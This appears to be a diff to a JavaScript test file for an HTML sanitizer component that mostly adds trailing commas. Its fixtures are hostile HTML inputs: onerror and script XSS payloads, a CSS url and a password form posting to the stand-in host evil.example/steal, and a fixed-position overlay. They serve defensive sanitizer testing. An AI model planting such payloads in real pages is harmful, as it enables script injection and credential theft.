@@ -8,15 +8,15 @@ describe('SanitizedHtml', () => {
     render(SanitizedHtml, {
       props: {
         profile: 'highlighted-code',
-        html: '<pre><code><span style="color:#F97583;font-style:italic;font-weight:700;position:fixed;background-image:url(https://evil.example/image)" onerror="alert(1)">const</span></code></pre>'
-      }
+        html: '<pre><code><span style="color:#F97583;font-style:italic;font-weight:700;position:fixed;background-image:url(https://evil.example/image)" onerror="alert(1)">const</span></code></pre>',
+      },
     })
 
     const token = screen.getByText('const')
     expect(token).toHaveStyle({
       color: '#F97583',
       fontStyle: 'italic',
-      fontWeight: '700'
+      fontWeight: '700',
     })
     expect(token).not.toHaveAttribute('onerror')
     expect(token.style.position).toBe('')
@@ -29,21 +29,21 @@ describe('SanitizedHtml', () => {
       render(SanitizedHtml, {
         props: {
           profile: 'highlighted-code',
-          html: `<${tag} data-testid="styled" style="color:red">`
-        }
+          html: `<${tag} data-testid="styled" style="color:red">`,
+        },
       })
 
       expect(screen.getByTestId('styled')).not.toHaveAttribute('style')
-    }
+    },
   )
 
   it('keeps the default profile isolated and strips styles when the profile changes', async () => {
     const html = '<span style="color:red">token</span>'
     const { rerender } = render(SanitizedHtml, {
-      props: { html, profile: 'highlighted-code' }
+      props: { html, profile: 'highlighted-code' },
     })
     render(SanitizedHtml, {
-      props: { html: '<span style="color:blue">default</span>' }
+      props: { html: '<span style="color:blue">default</span>' },
     })
 
     expect(screen.getByText('default')).not.toHaveAttribute('style')
@@ -60,10 +60,10 @@ describe('SanitizedHtml', () => {
           '<a href="https://example.com" target="_blank" rel="noopener noreferrer">Link</a>',
           '<video controls><source src="video.mp4"></video>',
           '<img src="x" onerror="alert(1)">',
-          '<script>alert(1)</script>'
-        ].join('')
+          '<script>alert(1)</script>',
+        ].join(''),
       },
-      attrs: { 'data-testid': 'content' }
+      attrs: { 'data-testid': 'content' },
     })
 
     const content = screen.getByTestId('content')
@@ -79,9 +79,9 @@ describe('SanitizedHtml', () => {
     render(SanitizedHtml, {
       props: {
         as: 'span',
-        html: '<form action="https://evil.example/steal"><input type="password" name="pw"></form>'
+        html: '<form action="https://evil.example/steal"><input type="password" name="pw"></form>',
       },
-      attrs: { 'data-testid': 'content' }
+      attrs: { 'data-testid': 'content' },
     })
 
     expect(screen.getByTestId('content').innerHTML).not.toContain('<form')
@@ -90,7 +90,7 @@ describe('SanitizedHtml', () => {
   it('strips a bare input', () => {
     render(SanitizedHtml, {
       props: { as: 'span', html: '<input type="password" name="pw">' },
-      attrs: { 'data-testid': 'content' }
+      attrs: { 'data-testid': 'content' },
     })
 
     expect(screen.getByTestId('content').innerHTML).not.toContain('<input')
@@ -99,7 +99,7 @@ describe('SanitizedHtml', () => {
   it('strips a button', () => {
     render(SanitizedHtml, {
       props: { as: 'span', html: '<button type="submit">Sign in</button>' },
-      attrs: { 'data-testid': 'content' }
+      attrs: { 'data-testid': 'content' },
     })
 
     const content = screen.getByTestId('content')
@@ -111,9 +111,9 @@ describe('SanitizedHtml', () => {
     render(SanitizedHtml, {
       props: {
         as: 'span',
-        html: '<div style="position:fixed;inset:0;background:red">overlay</div>'
+        html: '<div style="position:fixed;inset:0;background:red">overlay</div>',
       },
-      attrs: { 'data-testid': 'content' }
+      attrs: { 'data-testid': 'content' },
     })
 
     const content = screen.getByTestId('content')
